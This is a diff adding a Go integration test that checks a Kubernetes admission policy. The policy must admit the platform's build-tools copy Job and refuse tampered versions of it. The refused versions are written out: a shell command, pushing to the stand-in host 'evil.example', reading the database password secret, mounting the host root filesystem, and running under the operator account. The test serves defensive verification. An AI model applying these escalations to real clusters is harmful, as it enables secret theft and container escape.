@@ -300,3 +300,52 @@ func TestAdmissionLetsTheAPIRunOnlyThePanelsOffsiteJobs(t *testing.T) {
 		}
 	}
 }
+
+func TestAdmissionLetsTheAPIRunTheBuildToolsCopyOnlyAsItsCronJobDoes(t *testing.T) {
+	api := k8sint.AsServiceAccount(t, platform.SAAPI)
+	c := newInClusterNodeControl(api, k8sint.Namespace(), nil)
+	ctx := context.Background()
+	copyJob := func() *batchv1.Job {
+		t.Helper()
+		j, err := c.cronJobRun(ctx, platform.BuildToolsCronJobName, "felis-build-tools-admission", nil, "", 2)
+		if err != nil {
+			t.Fatal(err)
+		}
+		return j
+	}
+
+	if err := api.Create(ctx, copyJob(), client.DryRunAll); err != nil {
+		t.Errorf("the build-tools copy: %v", err)
+	}
+
+	pod := func(j *batchv1.Job) *corev1.PodSpec { return &j.Spec.Template.Spec }
+	yes := true
+	tampered := []struct {
+		name string
+		edit func(*batchv1.Job)
+	}{
+		{"as felis-operator", func(j *batchv1.Job) { pod(j).ServiceAccountName = platform.SAOperator }},
+		{"with a service account token", func(j *batchv1.Job) { pod(j).AutomountServiceAccountToken = &yes }},
+		{"a shell", func(j *batchv1.Job) {
+			pod(j).Containers[0].Command, pod(j).Containers[0].Args = []string{"/bin/sh", "-c"}, []string{"id"}
+		}},
+		{"pushing to another registry", func(j *batchv1.Job) {
+			pod(j).Containers[0].Args = []string{"mirror-build-tools", "-config", "/etc/felis/felis.toml", "-endpoint", "evil.example:5000", "-status", "", "-secrets-env", ""}
+		}},
+		{"reading the database password", func(j *batchv1.Job) {
+			pod(j).Containers[0].Env = append(pod(j).Containers[0].Env, corev1.EnvVar{Name: "PW", ValueFrom: &corev1.EnvVarSource{
+				SecretKeyRef: &corev1.SecretKeySelector{LocalObjectReference: corev1.LocalObjectReference{Name: "felis-db-password"}, Key: "password"},
+			}})
+		}},
+		{"the host's disk", func(j *batchv1.Job) {
+			pod(j).Volumes = append(pod(j).Volumes, corev1.Volume{Name: "host", VolumeSource: corev1.VolumeSource{HostPath: &corev1.HostPathVolumeSource{Path: "/"}}})
+		}},
+	}
+	for _, tc := range tampered {
+		j := copyJob()
+		tc.edit(j)
+		if err := api.Create(ctx, j, client.DryRunAll); !k8sint.DeniedBy(err, "felis-api-jobs") {
+			t.Errorf("a build-tools Job %s: %v, want the Jobs policy to refuse it", tc.name, err)
+		}
+	}
+}
